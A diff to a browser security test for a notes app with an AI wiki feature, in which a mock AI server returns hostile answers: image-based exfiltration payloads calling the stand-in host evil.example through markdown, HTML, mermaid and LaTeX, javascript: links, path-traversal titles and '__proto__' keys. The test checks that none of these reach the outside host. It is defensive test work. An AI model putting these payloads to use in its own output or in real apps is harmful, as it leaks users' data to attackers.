@@ -139,6 +139,16 @@ const CONVERSATION = {
 // an answer that tries to get text out through the address of a picture, once it is saved as a note
 const LEAKS = ['![x](http://evil.example/leak.png?secret)', '![x][r]\n\n[r]: http://evil.example/leak.png?ref', '<img src="http://evil.example/leak.png?html">', '```mermaid\nflowchart LR\n A@{ img: "http://evil.example/leak.png?diagram", w: 9, h: 9 }\n```', '$\\includegraphics{http://evil.example/leak.png?math}$']
 
+// the AI wiki: hostile statements first, then a hostile page in which every block names a source
+function wikiAnswer(asked) {
+  if (asked.includes('collect statements')) {
+    const facts = [...HTML, IMG, `[x](javascript:${JS})`, ...LEAKS].map((s) => ({ text: s, from: [1, 999] }))
+    return JSON.stringify({ topics: [{ title: `../../${IMG}`, facts }, { title: '__proto__', facts }, { title: 'constructor', facts: [{ text: { a: 1 }, from: 'x' }] }, 5], end: true })
+  }
+  if (!asked.includes('<fact id=')) return null
+  return `SUMMARY: ${IMG} [x](javascript:${JS})\n\n${[MARKDOWN, ...LEAKS].join('\n\n').split('\n\n').map((b) => `${b} [1]`).join('\n\n')}\n\nEND`
+}
+
 // ---- harmless content that must keep working -------------------------------------------
 
 const GOOD = [
@@ -204,11 +214,15 @@ function notion() {
 // ---- run ---------------------------------------------------------------------------------
 
 // the "website" with a picture, and an AI that answers with an attack
-const outside = createServer((req, res) => {
+const outside = createServer(async (req, res) => {
   if (req.url === '/picture.png') return res.writeHead(200, { 'Content-Type': 'image/png' }).end(PNG)
   if (req.url.endsWith('/chat/completions')) {
     res.writeHead(200, { 'Content-Type': 'text/event-stream' })
     for (const odd of ['5', '[]', '{"choices":[5]}', '{"choices":[{"delta":{"content":7}}]}', '{"error":null}']) if (odd !== '{"error":null}') res.write(`data: ${odd}\n\n`)
+    let asked = ''
+    for await (const chunk of req) asked += chunk
+    const wiki = wikiAnswer(asked)
+    if (wiki) return res.end(`data: ${JSON.stringify({ choices: [{ delta: { content: wiki } }] })}\n\ndata: [DONE]\n\n`)
     for (const part of ['The needle [1]. ', MARKDOWN, `\n\n$${FORMULAS[0]}$\n\n`, LEAKS.join('\n\n')]) res.write(`data: ${JSON.stringify({ choices: [{ delta: { content: part } }] })}\n\n`)
     return res.end('data: [DONE]\n\n')
   }
@@ -382,6 +396,46 @@ try {
   await page.waitForTimeout(1500)
   await inspect('answer saved as a note')
   check(!requests.slice(before).some((u) => u.includes('evil.example')), 'a saved answer asks no other website for anything')
+
+  // second brain and AI wiki
+  await call('/brain', 'PUT', { on: true, wiki: true, lang: 'en' })
+  await call('/brain/capture', 'POST', { text: MARKDOWN })
+  await call('/brain/capture', 'POST', { text: `${IMG} javascript:${JS}` })
+  await page.goto(`${base}/?${new URLSearchParams({ share_title: IMG, share_text: MARKDOWN, share_url: `javascript:${JS}` })}`)
+  await page.waitForSelector('.modal textarea')
+  await inspect('text shared from another app')
+  await page.goto(base)
+  await page.locator('.nav-item', { hasText: 'Second brain' }).click()
+  await page.locator('.brain-inbox .btn').waitFor()
+  await inspect('overview of the second brain')
+  await page.locator('.brain-inbox .btn').click()
+  await page.waitForSelector('.brain-sort .ProseMirror')
+  await page.waitForTimeout(1500)
+  await inspect('sorting the inbox')
+  await call('/wikis', 'POST', { title: 'Hostile wiki', folder: 'Hostile wiki', scope: { folders: [], notes: [old.id] } }).catch((e) => problems.push(e.message))
+  const wikiFrom = requests.length
+  await page.locator('.nav-item', { hasText: 'AI wiki' }).click()
+  await page.locator('.brain-name', { hasText: 'Hostile wiki' }).click()
+  await page.getByText('Build wiki …').click()
+  await page.getByText('Send and make proposals').click()
+  await page.waitForSelector('.wiki-proposals li')
+  for (const b of await page.locator('.wiki-proposals .brain-name').all()) await b.click()
+  await page.waitForTimeout(1500)
+  check((await page.locator('.wiki-proposals').innerText()).includes('onerror'), 'the hostile answer became a proposal')
+  await inspect('proposed wiki pages')
+  await page.getByText('Accept all').click()
+  await page.getByText('The wiki is up to date.').waitFor()
+  const pages = (await (await fetch(`${base}/api/notes`)).json()).filter((n) => n.path.startsWith('Hostile wiki/'))
+  check(pages.length >= 2, 'wiki pages are only written to the folder of the wiki')
+  for (const n of pages) {
+    await page.locator('.wiki-page .brain-name', { hasText: n.title }).first().click()
+    await page.waitForSelector('.ProseMirror')
+    await page.waitForTimeout(800)
+    await inspect(`wiki page "${n.title.slice(0, 20)}"`)
+    await page.locator('.nav-item', { hasText: 'AI wiki' }).click() // opens the wiki looked at last
+    await page.waitForSelector('.wiki-page .brain-name')
+  }
+  check(!requests.slice(wikiFrom).some((u) => u.includes('evil.example')), 'the wiki asks no other website for anything')
 
   // AI chat
   await open('Links')
